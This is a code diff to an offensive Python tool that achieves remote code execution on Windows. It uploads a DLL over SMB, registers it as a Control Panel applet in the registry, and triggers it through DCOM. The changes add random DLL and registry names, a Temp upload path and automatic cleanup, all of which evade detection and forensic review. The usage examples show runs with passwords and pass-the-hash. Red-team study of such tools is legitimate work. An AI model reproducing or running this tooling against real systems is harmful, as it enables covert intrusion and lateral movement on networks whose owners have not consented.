@@ -48,18 +48,29 @@ IID_IOpenControlPanel = uuidtup_to_bin(('D11AD862-66DE-4DF4-BF6C-1F5621996AF1', 
 # Registry path
 CPL_REGISTRY_PATH = 'Software\\Microsoft\\Windows\\CurrentVersion\\Control Panel\\Cpls'
 
-# Default DLL names (verified to NOT exist in Windows)
-# These names look legitimate but are not real Windows DLLs
+# Default DLL names - now uses random names
+# Generated at runtime for each execution
 DEFAULT_DLL_NAMES = {
-    'hkcu': 'paboressvc.dll',      # Looks like a service component (pa = print/audio)
-    'hklm': 'diagsrvc.dll'          # Looks like diagnostics service
+    'hkcu': None,  # Will be generated randomly
+    'hklm': None   # Will be generated randomly
 }
 
-# Default registry names
+# Default registry names - also random
 DEFAULT_REG_NAMES = {
-    'hkcu': 'PrintAssistant',
-    'hklm': 'DiagnosticsService'
+    'hkcu': None,  # Will be generated randomly
+    'hklm': None   # Will be generated randomly
 }
+
+# Default upload path
+DEFAULT_UPLOAD_PATH = 'C:\\Windows\\Temp'
+
+
+def generate_random_name(length=10, extension=None):
+    """Generate random alphanumeric name"""
+    name = ''.join(random.choices(string.ascii_lowercase + string.digits, k=length))
+    if extension:
+        return f"{name}.{extension}"
+    return name
 
 
 # =============================================================================
@@ -236,8 +247,8 @@ class CPLTrigger:
         
         Args:
             local_path: Local path to DLL file
-            remote_name: Name for the DLL on target (default: based on hive)
-            upload_path: Custom upload directory (default: C:\Windows\System32)
+            remote_name: Name for the DLL on target (default: random 10 chars)
+            upload_path: Custom upload directory (default: C:\Windows\Temp)
             use_hklm: Whether using HKLM (affects default name)
             
         Returns:
@@ -249,22 +260,20 @@ class CPLTrigger:
             dll_data = f.read()
         logger.info(f"[*] DLL size: {len(dll_data)} bytes")
 
-        # Use default name based on hive if not specified
+        # Generate random name if not specified
         if not remote_name:
-            hive_key = 'hklm' if use_hklm else 'hkcu'
-            remote_name = DEFAULT_DLL_NAMES[hive_key]
+            remote_name = generate_random_name(10, 'dll')
         elif not remote_name.lower().endswith('.dll'):
             remote_name += '.dll'
         
-        # Determine upload directory
-        if upload_path:
-            # Custom path specified
-            if upload_path.endswith('\\'):
-                upload_path = upload_path[:-1]
-            remote_path = f"{upload_path}\\{remote_name}"
-        else:
-            # Default to System32
-            remote_path = f"C:\\Windows\\System32\\{remote_name}"
+        # Use Temp as default upload path
+        if not upload_path:
+            upload_path = DEFAULT_UPLOAD_PATH
+        
+        # Build full remote path
+        if upload_path.endswith('\\'):
+            upload_path = upload_path[:-1]
+        remote_path = f"{upload_path}\\{remote_name}"
         
         # Convert to SMB path
         if remote_path.upper().startswith("C:\\"):
@@ -285,6 +294,7 @@ class CPLTrigger:
 
         logger.info(f"[+] DLL uploaded successfully")
         self.uploaded_path = remote_path
+        self.dll_name = remote_name
         return remote_path
 
     def register_cpl(self, dll_path, name=None, use_hklm=False):
@@ -293,13 +303,12 @@ class CPLTrigger:
         
         Args:
             dll_path: Full path to DLL on target
-            name: Registry value name (default: based on hive)
+            name: Registry value name (default: random 8 chars)
             use_hklm: Use HKLM instead of HKCU
         """
-        # Use default name based on hive if not specified
+        # Generate random name if not specified
         if not name:
-            hive_key = 'hklm' if use_hklm else 'hkcu'
-            name = DEFAULT_REG_NAMES[hive_key]
+            name = generate_random_name(8)
 
         self.use_hklm = use_hklm
         self.registry_name = name
@@ -657,43 +666,6 @@ class CPLTrigger:
         """Just trigger (assumes DLL already registered)"""
         return self.trigger(timeout=timeout)
 
-    def cleanup_only(self, reg_name=None, clean_path=None, upload_path=None, use_hklm=False,
-                     cleanup_registry=True, cleanup_file=True):
-        """
-        Standalone cleanup operation
-        
-        Args:
-            reg_name: Registry value name to delete
-            clean_path: File path to delete (overrides default)
-            upload_path: Upload directory used (to construct default path)
-            use_hklm: Use HKLM instead of HKCU
-            cleanup_registry: Whether to cleanup registry
-            cleanup_file: Whether to cleanup file
-        """
-        # Set defaults based on hive if not specified
-        if not reg_name:
-            hive_key = 'hklm' if use_hklm else 'hkcu'
-            reg_name = DEFAULT_REG_NAMES[hive_key]
-            
-        if not clean_path:
-            hive_key = 'hklm' if use_hklm else 'hkcu'
-            dll_name = DEFAULT_DLL_NAMES[hive_key]
-            if upload_path:
-                if upload_path.endswith('\\'):
-                    upload_path = upload_path[:-1]
-                clean_path = f"{upload_path}\\{dll_name}"
-            else:
-                clean_path = f"C:\\Windows\\System32\\{dll_name}"
-            
-        self.registry_name = reg_name
-        self.uploaded_path = clean_path
-        self.use_hklm = use_hklm
-        
-        return self.cleanup(
-            registry=cleanup_registry,
-            file=cleanup_file
-        )
-
 
 def main():
     banner = """
@@ -704,9 +676,10 @@ def main():
 ║  Process:   DLL loads in dllhost.exe (COM Surrogate)               ║
 ║  Registry:  HKCU or HKLM\\...\\Control Panel\\Cpls                   ║
 ║                                                                    ║
-║  Default DLL names:                                                ║
-║    HKCU: paboressvc.dll   (Registry: PrintAssistant)               ║
-║    HKLM: diagsrvc.dll     (Registry: DiagnosticsService)           ║
+║  Features:                                                         ║
+║    - Random DLL name (10 chars) in C:\\Windows\\Temp                 ║
+║    - Random registry name (8 chars)                                ║
+║    - Auto cleanup after execution (dllhost + registry + file)      ║
 ║                                                                    ║
 ║  Based on Kaspersky research by Haidar Kabibo                      ║
 ╚════════════════════════════════════════════════════════════════════╝
@@ -718,19 +691,19 @@ def main():
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog='''
 Examples:
-  # Test DCOM connectivity first (recommended before execution)
+  # Test DCOM connectivity first (recommended)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --dcom-test
   
-  # Basic execution (HKCU, default names, uploads to System32)
+  # Basic execution (auto cleanup after)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll
   
-  # Use HKLM with default names
+  # Use HKLM instead of HKCU
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll --hklm
   
   # Custom DLL name
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll -n customsvc.dll
   
-  # Custom upload path (not System32)
+  # Custom upload path
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll --upload-path 'C:\\ProgramData'
   
   # With NTLM hash (pass-the-hash)
@@ -739,17 +712,11 @@ Examples:
   # First time setup (init trigger)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll --init
   
+  # Execute WITHOUT cleanup (leave DLL and registry on target)
+  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll --no-cleanup
+  
   # Trigger only (DLL already registered)
   %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --trigger-only
-  
-  # Execute with cleanup after
-  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' -f payload.dll --cleanup
-  
-  # Cleanup only (using default names)
-  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --cleanup-only
-  
-  # Cleanup only with custom path
-  %(prog)s -i 192.168.1.10 -d DOMAIN -u admin -p 'password' --cleanup-only --clean-path 'C:\\ProgramData\\evil.dll' --reg-name MyEntry
 '''
     )
     
@@ -765,9 +732,9 @@ Examples:
     # Optional arguments
     parser.add_argument('-d', '--domain', default='', help='Domain name')
     parser.add_argument('-f', '--file', help='Local DLL file to upload')
-    parser.add_argument('-n', '--name', help='Name for DLL file (default: paboressvc.dll/diagsrvc.dll)')
-    parser.add_argument('--reg-name', help='Registry value name (default: PrintAssistant/DiagnosticsService)')
-    parser.add_argument('--upload-path', help='Custom upload directory (default: C:\\Windows\\System32)')
+    parser.add_argument('-n', '--name', help='DLL filename on target (default: random 10 chars)')
+    parser.add_argument('--reg-name', help='Registry value name (default: random 8 chars)')
+    parser.add_argument('--upload-path', help='Upload directory (default: C:\\Windows\\Temp)')
     
     # Options
     options_group = parser.add_argument_group('Options')
@@ -779,20 +746,10 @@ Examples:
                                help='Only trigger (skip upload/register)')
     options_group.add_argument('--dcom-test', action='store_true',
                                help='Test DCOM connectivity before execution')
+    options_group.add_argument('--no-cleanup', action='store_true',
+                               help='Do NOT cleanup after execution (default: auto cleanup)')
     options_group.add_argument('--timeout', type=int, default=5,
                                help='DCOM call timeout in seconds (default: 5)')
-    
-    # Cleanup options
-    cleanup_group = parser.add_argument_group('Cleanup')
-    cleanup_group.add_argument('--cleanup', action='store_true',
-                               help='Cleanup registry and file after execution')
-    cleanup_group.add_argument('--cleanup-only', action='store_true',
-                               help='Only cleanup (no execution)')
-    cleanup_group.add_argument('--cleanup-registry', action='store_true',
-                               help='Cleanup registry entry only')
-    cleanup_group.add_argument('--cleanup-file', action='store_true',
-                               help='Cleanup uploaded file only')
-    cleanup_group.add_argument('--clean-path', help='File path to cleanup (overrides default)')
     
     # Other
     parser.add_argument('-v', '--verbose', action='store_true', help='Verbose output')
@@ -808,8 +765,8 @@ Examples:
         sys.exit(1)
 
     # Validate arguments based on mode
-    if not args.trigger_only and not args.cleanup_only and not args.dcom_test and not args.file:
-        logger.error("[-] Must specify -f/--file, --trigger-only, --cleanup-only, or --dcom-test")
+    if not args.trigger_only and not args.dcom_test and not args.file:
+        logger.error("[-] Must specify -f/--file, --trigger-only, or --dcom-test")
         sys.exit(1)
 
     # Create trigger instance
@@ -828,22 +785,6 @@ Examples:
             # DCOM test only
             success = trigger.dcom_test(timeout=args.timeout)
             
-        elif args.cleanup_only:
-            # Cleanup only mode
-            do_reg = not args.cleanup_file  # If only file specified, skip registry
-            do_file = not args.cleanup_registry  # If only registry specified, skip file
-            if not args.cleanup_file and not args.cleanup_registry:
-                do_reg = do_file = True  # Default: both
-                
-            success = trigger.cleanup_only(
-                reg_name=args.reg_name,
-                clean_path=args.clean_path,
-                upload_path=args.upload_path,
-                use_hklm=args.hklm,
-                cleanup_registry=do_reg,
-                cleanup_file=do_file
-            )
-            
         elif args.trigger_only:
             # Just trigger
             success = trigger.trigger_only(timeout=args.timeout)
@@ -860,8 +801,8 @@ Examples:
                 init=args.init
             )
 
-            # Cleanup if requested after execution
-            if success and args.cleanup:
+            # Auto cleanup after execution (unless --no-cleanup specified)
+            if success and not args.no_cleanup:
                 logger.info("")
                 logger.info("[*] Waiting 3 seconds before cleanup...")
                 time.sleep(3)
